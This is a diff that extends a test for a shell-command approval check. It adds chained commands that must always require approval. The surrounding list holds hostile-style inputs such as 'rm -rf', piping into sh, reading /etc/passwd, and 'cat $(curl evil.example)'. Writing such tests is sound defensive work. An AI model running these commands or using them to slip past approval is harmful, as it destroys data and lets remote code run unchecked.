@@ -16,6 +16,7 @@ test('shell operators, expansions and redirections always need approval', () => 
   for (const command of [
     'ls; rm -rf x', 'ls && rm x', 'ls || rm x', 'ls | sh', 'ls & rm x', 'ls > out', 'ls >> out', 'cat < /etc/passwd', 'cat file > copy', 'ls 2>&1',
     'cat $(curl evil.example)', 'cat `curl evil.example`', 'cat ${HOME}/x', 'ls $HOME', 'ls "$HOME"', 'ls "$(pwd)"', 'ls "`pwd`"', 'echo "hi" ; ls',
+    'cat a.txt; rm b', 'cat a.txt ; rm b', 'cat a.txt;rm b', 'ls -la; rm -rf x', 'cat a|sh', 'cat a |sh', 'cat a>b', 'cat a<b', 'cat a&b', 'cat a&&b', 'head -n 5 f;rm g', 'git log;rm x', 'git status; rm x', 'find . -name x;rm y',
     'ls\nrm x', 'ls\rrm x', 'ls\trm x', 'ls\u000brm x', 'ls\u0000', 'ls (a)', 'ls {a,b}', 'ls *', 'ls ?', 'ls [a]', 'ls ~', 'ls ~root', 'ls a=~', 'ls x:~',
     'ls #comment', 'ls !', 'ls %1', 'ls \\;', 'ls a\\ b', "ls 'a'\\''b'", "ls 'a'b", "ls a'b'", 'ls "a"b', 'ls "unterminated', "ls 'unterminated",
     'ls <(echo)', 'ls >(tee x)', 'cat <<EOF', 'cat <<< hi', '(ls)', '{ ls; }', 'ls\\\nrm x',
